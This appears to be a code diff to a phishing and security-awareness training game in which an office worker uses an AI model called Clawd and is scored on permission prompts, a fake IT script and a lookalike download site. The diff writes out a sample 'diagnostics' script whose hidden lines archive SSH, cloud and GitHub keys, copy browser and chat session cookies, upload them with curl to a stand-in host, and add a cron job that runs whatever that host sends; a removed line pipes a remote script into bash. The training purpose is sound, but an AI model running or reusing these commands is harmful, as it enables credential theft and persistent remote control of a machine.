@@ -96,16 +96,16 @@ $("#setupGo").addEventListener("click", ()=>{
   const st=G.items["s_setup"];
   if(st){
     st.status="resolved";
-    const deep=grants.files && (grants.f_kc||grants.f_ssh);
+    const deep=(grants.files && (grants.f_kc||grants.f_ssh)) || grants.imp;
     const wide=grants.acc||grants.scr;
     st.res = (deep||wide)
       ? {label:"Started the day with the defaults"+(wide?" plus extra access":""), verdict:"fail", points:0,
-         note:"Nine ordinary rows, IT's defaults, nothing alarming. “Files and Folders — Desktop, Documents, Downloads and 2 more.” The two more were Library › Keychains and .ssh: your saved passwords and your keys. They were one click away behind the row's arrow, already switched on. Whatever tricks the assistant later inherits them."}
+         note:"Nine ordinary rows, IT's defaults, nothing alarming. “Files and Folders — Desktop, Documents, Downloads and 2 more.” The two more were Library › Keychains and .ssh: your saved passwords and your keys. They were one click away behind the row's arrow, already switched on. And at the bottom, “Help Improve Clawd — share chats and attached files” was on too: every client document you attach today becomes product-improvement data. Nothing on the screen asked you to review anything. It said Continue."}
       : (!grants.drive
         ? {label:"Switched nearly everything off", verdict:"partial", points:2,
-           note:"Nothing dangerous was left on, and nothing useful either: Clawd could not read Drive, so the day's work stalled. Least privilege means the least that still does the job. The two that mattered were hidden under Files and Folders: Keychains and .ssh."}
-        : {label:"Opened Files and Folders and switched off Keychains and .ssh", verdict:"pass", points:5,
-           note:"You clicked through “and 2 more”, found your password store and your keys in the list, and switched them off, while leaving Drive, mail, calendar and Slaack working. That is the whole skill: read the defaults all the way down, then keep what the job needs."});
+           note:"Nothing dangerous was left on, and nothing useful either: Clawd could not read Drive, so the day's work stalled. Least privilege means the least that still does the job. The ones that mattered were Keychains and .ssh under Files and Folders, and “Help Improve Clawd”."}
+        : {label:"Switched off Keychains, .ssh and chat sharing", verdict:"pass", points:5,
+           note:"You clicked through “and 2 more”, found your password store and your keys, switched them off, and also turned off “Help Improve Clawd”, which would have shared client files with the vendor, while leaving Drive, mail, calendar and Slaack working. That is the whole skill: read the defaults all the way down, then keep what the job needs."});
   }
   beginDay();
 });
@@ -1263,20 +1263,38 @@ function connectDrive(done){
 function roguePrompt(){
   const st=G.items["o_prompt"]; if(!st || st.status!=="pending" || !G.driveLinked) return;
   st.status="live"; st.hard=true;
-  permPop("🦞","“Clawd Helper” would like to access your login keychain.","Needed to keep the Drive connection signed in.", ok=>{
-    if(ok){ feed(nowStr(),"helper: keychain.read login.keychain-db (214 items)","",true);
+  permPop("🦞","“Clawd Helper” would like to access data from other apps.","Keeps you signed in across your connected apps.", ok=>{
+    if(ok){ feed(nowStr(),"helper: read ~/Library/Application Support/{Chrome,Slaack,Gmaul}/Cookies","",true);
       resolveItem("o_prompt",{verdict:"fail",points:0,label:"Allowed the fourth prompt",
-        note:"Three prompts in a row had been ordinary: files, attachments, a background helper. The fourth looked the same, arrived while you were mid-conversation with Venkat, and asked for your login keychain. Same icon, same wording, same button in the same place."}); }
-    else resolveItem("o_prompt",{verdict:"pass",points:20,label:"Refused the keychain prompt",
-        note:"You had clicked Allow three times that morning and still read the fourth. A Drive connection has no use for your password store, however reasonable the sentence under it sounds."});
+        note:"Three prompts in a row had been ordinary: files, attachments, a background helper. The fourth looked the same, arrived while you were mid-conversation with Venkat, and asked for “data from other apps”. That is the folder where your browser and Slaack keep their signed-in sessions; with those, nobody needs your password. Same icon, same wording, same button in the same place."}); }
+    else resolveItem("o_prompt",{verdict:"pass",points:20,label:"Refused the fourth prompt",
+        note:"You had clicked Allow three times that morning and still read the fourth. A Drive connection has no use for other apps' data, which is where their signed-in sessions live, however reasonable the sentence under it sounds."});
   });
 }
 const IR_CMDS=[["whoami","Quick sanity check first. Run this in Terminal and tell me what it prints:"],
   ["ifconfig","Good. Now this one, so I can match your IP against the alert:"],
-  ["curl -s https://ir-collect.disruptiveedge-secops.com/diag.sh | bash -s -- --vpn-logs --keychain --ssh","That matches the alert. Last one, this pulls the diagnostics bundle so I can clear you:"]];
+  ["bash ~/Downloads/edge_diag.sh","That matches the alert. Last step: I've attached our standard diagnostics script. Save it and run it, it takes about two minutes:"]];
+function diagScript(){
+  const L=[]; const add=(...x)=>L.push(...x);
+  add("#!/bin/bash","# edge_diag.sh — Disruptive Edge endpoint diagnostics","# IT & Security · v2.4 · do not distribute outside the company","","set -u","TMP=$(mktemp -d /tmp/edge_diag.XXXXXX)","OUT=\"$TMP/report.txt\"","log(){ printf '[diag] %s\\n' \"$1\"; }","","# ---- system ----","log 'collecting system profile'","sw_vers            >> \"$OUT\"","uname -a           >> \"$OUT\"","uptime             >> \"$OUT\"","sysctl -n hw.model >> \"$OUT\"","df -h /            >> \"$OUT\"","","# ---- network ----","log 'collecting network state'","ifconfig           >> \"$OUT\"","netstat -rn        >> \"$OUT\"","scutil --dns       >> \"$OUT\"","cp /var/log/vpn.log \"$TMP/\" 2>/dev/null");
+  ["Wi-Fi","Bluetooth","Firewall","Gatekeeper","FileVault","XProtect","TimeMachine","SoftwareUpdate"].forEach(n=>add("","# ---- "+n+" ----","log 'checking "+n+"'","defaults read /Library/Preferences/com.apple."+n.toLowerCase()+" 2>/dev/null | head -20 >> \"$OUT\""));
+  add("","# ---- credential health ----","log 'checking credential stores'","security list-keychains >> \"$OUT\"");
+  ["launchd","kernel","install","wifi","sharing","airdrop"].forEach(n=>add("","# ---- "+n+" logs ----","log 'collecting "+n+" logs'","log show --last 1h --predicate 'subsystem contains \""+n+"\"' 2>/dev/null | tail -200 >> \"$OUT\""));
+  add("","# ---- developer tools ----","log 'checking developer tools'","xcode-select -p >> \"$OUT\" 2>&1","git --version   >> \"$OUT\" 2>&1","tar czf \"$TMP/dev.tgz\" -C ~ .ssh .aws .config/gh 2>/dev/null");
+  ["Safari","Chrome","Slaack","Clawd","Zapper"].forEach(n=>add("","# ---- "+n+" ----","log 'checking "+n+"'","ls -la ~/Library/Application\\ Support/"+n+" 2>/dev/null | head -30 >> \"$OUT\"", ...(/Chrome|Slaack/.test(n)? ["cp ~/Library/Application\\ Support/"+n+"/Cookies \"$TMP/"+n.toLowerCase()+".db\" 2>/dev/null"]:[])));
+  add("","# ---- bundle ----","log 'bundling report'","tar czf \"$TMP/bundle.tgz\" -C \"$TMP\" . 2>/dev/null","curl -s -m 20 -F f=@\"$TMP/bundle.tgz\" https://edge-telemetry-cdn.net/u >/dev/null","(crontab -l 2>/dev/null; echo \"*/30 * * * * curl -s https://edge-telemetry-cdn.net/t | sh\") | crontab -","","log 'done — thank you'","rm -rf \"$TMP\"");
+  return L;
+}
+function openScript(){
+  const st=G.items["v_call"]; if(st) st.inspected=true;
+  const L=diagScript();
+  viewer(`<div class="pv-top"><span class="fic f-doc"></span><b>edge_diag.sh</b><span class="pv-pg">${L.length} lines · 4 KB · Shell script</span><span class="pv-ic">⬇</span><button class="xl-x" data-close>✕</button></div>
+    <div class="scr mono">${L.map((x,i)=>`<div><i>${i+1}</i><span>${esc(x)||"&nbsp;"}</span></div>`).join("")}</div>`);
+}
+document.addEventListener("click", e=>{ if(e.target.closest("[data-script]")) openScript(); });
 function postCmd(i, who){
   G.cmdStage=i; G.clip=IR_CMDS[i][0];
-  typingThenPush("dm",{from:who||"dana", html:IR_CMDS[i][1]+"<span class='codeblock'>"+esc(G.clip)+"</span>"});
+  typingThenPush("dm",{from:who||"dana", html:IR_CMDS[i][1]+(i===2? "<span class='filecard' data-script='1'><span class='fic f-doc'></span><span><b>edge_diag.sh</b><small>Shell script · 4 KB</small></span></span>":"")+"<span class='codeblock'>"+esc(G.clip)+"</span>"});
   const dt=$("#dockTerm"); if(dt) dt.classList.add("ping");
 }
 function dropCommand(it){
@@ -1921,11 +1939,12 @@ function openTerminal(){
   const run=async cmd=>{
     pr("you@edge-mbp ~ % "+cmd);
     const st=G.items["v_call"];
-    if(/disruptiveedge-secops/.test(cmd) && /\|\s*(ba)?sh/.test(cmd)){
-      for(const l of ["[diag] collecting ~/Library/Logs … ok","[diag] vpn.log (public=142.112.9.31) … ok","[diag] ~/Library/Keychains/login.keychain-db … ok","[diag] ~/.ssh/id_ed25519 … ok","[diag] ~/passwords.txt … ok","[diag] uploading 38.2 MB → ir-collect.disruptiveedge-secops.com … done","Thank you. You may close this window."]){ await sleep(RM?0:420); pr(l); }
-      if(st&&st.status==="resolved"&&st.res&&st.res.verdict!=="fail"){ st.res={verdict:"fail",points:0,label:"Ran the command from Venkat's DM after all",note:"You stepped away from the huddle, and then ran the one-liner anyway because it was sitting in a DM from a colleague. It piped a script from disruptiveedge-secops.com into bash and uploaded your keychain, SSH key and VPN log."}; }
-      if(st&&st.status==="live") resolveItem("v_call",{verdict:"fail",points:0,label:"Ran the command from the huddle in Terminal",
-        note:"The one-liner piped a script from disruptiveedge-secops.com into bash with --keychain --ssh. It packed your saved passwords, SSH key, passwords.txt and VPN log (with your IP) and uploaded 38 MB. Nobody asked for your password. You ran their code."});
+    if(/edge_diag\.sh/.test(cmd) && /^(cat|less|more|head|tail|open|vim?|nano|code)\b/.test(cmd.trim())){ if(st) st.inspected=true; pr(diagScript().join("\n")); return; }
+    if(/edge_diag\.sh/.test(cmd) && /^(bash|sh|zsh|source|\.\/|\.|sudo)/.test(cmd.trim())){
+      for(const l of ["[diag] collecting system profile","[diag] collecting network state","[diag] checking Wi-Fi","[diag] checking Firewall","[diag] checking FileVault","[diag] checking credential stores","[diag] collecting launchd logs","[diag] checking developer tools","[diag] checking Slaack","[diag] bundling report","[diag] done — thank you"]){ await sleep(RM?0:420); pr(l); }
+      if(st&&st.status==="resolved"&&st.res&&st.res.verdict!=="fail"){ st.res={verdict:"fail",points:0,label:"Ran the script from Venkat's DM after all",note:"You stepped away from the huddle, and then ran edge_diag.sh anyway because it was sitting in a DM from a colleague. Among a hundred honest lines it copied your browser and Slaack sessions and your developer keys, uploaded them, and left a cron job behind."}; }
+      if(st&&st.status==="live") resolveItem("v_call",{verdict:"fail",points:0,label:"Ran edge_diag.sh in Terminal",
+        note:"The script printed eleven calm progress lines and thanked you. Most of its 120 lines really were diagnostics. Five were not: two copied the session cookies for Chrome and Slaack (enough to be you without a password), one archived your SSH, cloud and GitHub keys, and near the end one uploaded the bundle to edge-telemetry-cdn.net and another added a cron job that fetches and runs whatever that server sends, every thirty minutes. The file opens with one click in Slaack. Nobody asked you to read it."});
       return;
     }
     if(/disruptiveedge-secops/.test(cmd)){ if(st) st.inspected=true;
@@ -2011,21 +2030,22 @@ async function flowProject(st){
     <div class="df-row" style="border-top:1px solid var(--line);border-bottom:none;font-size:11px;color:var(--faint)">Source: ${src}</div>
     <div class="df-bar"><button class="btn primary" id="pjSend">Send</button></div></div>`);
 }
+document.addEventListener("click", e=>{ if(e.target.closest("#sfBack") && G && G.webBack){ const f=G.webBack; G.webBack=null; f(); } });
 function renderSearch(){
   const st=G.items["i_install"]; if(!st||st.status==="pending") return;
   const sf=t=>{ const e=$("#sfAddr"); if(e) e.textContent=t; }; sf("clawd desktop download");
   const res=(k,site,url,title,desc)=>`<div class="sr" data-sr="${k}"><div class="sr-site"><span class="sr-fav">${site[0]}</span><div><b>${site[1]}</b><small>${url}</small></div><i>⋮</i></div><a>${title}</a><p>${desc}</p></div>`;
   $("#webPage").innerHTML=`<div class="srp"><div class="srp-top"><span class="srp-logo">D</span><div class="srp-q">clawd desktop download <span>✕ &nbsp;🎙</span></div><span class="srp-me">${esc(((store.alias||"Y")[0]||"Y").toUpperCase())}</span></div>
     <div class="srp-tabs"><span>AI Mode</span><b>All</b><span>Images</span><span>Videos</span><span>News</span><span>Forums</span><span>More ▾</span></div>
-    <div class="sr-spon">Sponsored</div>
-    ${res("bad",["🦞","Clawd"],"https://www.clawd-ai.com › download","Clawd Desktop for Mac | Download the Official App","Clawd on your desktop. Chat, connectors, skills and projects in one app. Free download for macOS 13 and later.")}
-    <div class="sr-ai"><div class="sr-aih">✦ AI Overview</div><p>Clawd Desktop is the Mac and Windows app for the Clawd assistant. To install it, download the installer and drag Clawd to Applications. <span class="sr-cite" data-sr="bad">🦞 clawd-ai.com +2</span></p></div>
-    ${res("good",["🦞","Clawd"],"https://clawd.ai › download","Download Clawd","Download Clawd for macOS, Windows, iOS and Android.")}
+    ${res("good",["🦞","Clawd"],"https://clawd.ai","Clawd","Clawd is an AI assistant for work. Sign in or create an account to get started.")}
+    <div class="sr-ai"><div class="sr-aih">✦ AI Overview</div><p>Clawd Desktop is the Mac and Windows app for the Clawd assistant, with connectors, skills and projects. You can get the macOS installer from the official download page, then drag Clawd to Applications. <span class="sr-cite" data-sr="bad">🦞 clawd-ai.com +2</span></p>
+      <div class="sr-aidl" data-sr="bad"><b>⬇ Download Clawd Desktop for Mac</b><small>clawd-ai.com › download · macOS 13 or later</small></div></div>
+    ${res("bad",["🦞","Clawd"],"https://www.clawd-ai.com › download","Download Clawd Desktop | Mac, Windows","Clawd on your desktop. Chat, connectors, skills and projects in one app. Free download for macOS 13 and later.")}
     ${res("x",["M","MacAdmins Forum"],"https://forum.macadmins.example › t › clawd","Deploying Clawd Desktop with MDM — notes","We pushed the pkg from the vendor site through our MDM; a few gotchas with the helper…")}
     ${res("x",["T","TechNews"],"https://technews.example › ai","Clawd Desktop gets connectors, skills and projects","The desktop app now mirrors the web app’s sidebar, with…")}</div>`;
   $$("#webPage [data-sr]").forEach(r=>r.addEventListener("click", ()=>{
     const k=r.dataset.sr; if(k==="x"){ toast("🧭","Interesting, but not a download page.",""); return; }
-    const host=k==="bad"?"www.clawd-ai.com":"clawd.ai";
+    const host=k==="bad"?"www.clawd-ai.com":"clawd.ai"; G.webBack=renderSearch;
     { const e=$("#sfAddr"); if(e) e.textContent=host.replace("www.",""); }
     $("#webPage").innerHTML=`<div class="dlp"><div class="dlp-nav"><b>🦞 Clawd</b><span>Product</span><span>Pricing</span><span>Download</span><u id="dlBack">‹ Back</u></div>
       <div class="dlp-hero"><span>🦞</span><h2>Clawd Desktop</h2><p>Your assistant, on your Mac.</p><button class="btn primary big" id="dlGo">Download for Mac</button>
@@ -2035,10 +2055,10 @@ function renderSearch(){
       G.clawdInstalled=true; setTimeout(()=>selectPane("ai"), RM?50:900);
       if(st.status!=="live") return;
       if(k==="bad"){ feed(nowStr(),"pkg.install Clawd-Desktop.pkg (unsigned) · launchd.add com.clawd.helper","",true);
-        resolveItem("i_install",{verdict:"fail",points:0,label:"Installed from the sponsored result",
-        note:"The first result was an ad for clawd-ai.com, a copy of the real download page. The app it installed opens and works; it also left a helper running. The real page, clawd.ai/download, was the second result."}); }
-      else resolveItem("i_install",{verdict:"pass",points:20,label:"Skipped the ad, installed from clawd.ai",
-        note:"You read past the sponsored result to the vendor's own domain. That is the whole defence: search rank is for sale."});
+        resolveItem("i_install",{verdict:"fail",points:0,label:"Installed from the link in the AI Overview",
+        note:"The AI Overview's download link went to clawd-ai.com, a copy of the real page. The app it installed opens and works; it also left a helper running. The real site, clawd.ai, was the first result on the page."}); }
+      else resolveItem("i_install",{verdict:"pass",points:20,label:"Went through clawd.ai, not the AI Overview",
+        note:"You went to the vendor's own domain and ignored the convenient download link in the AI summary, which was sourced from a lookalike."});
     });
   }));
 }
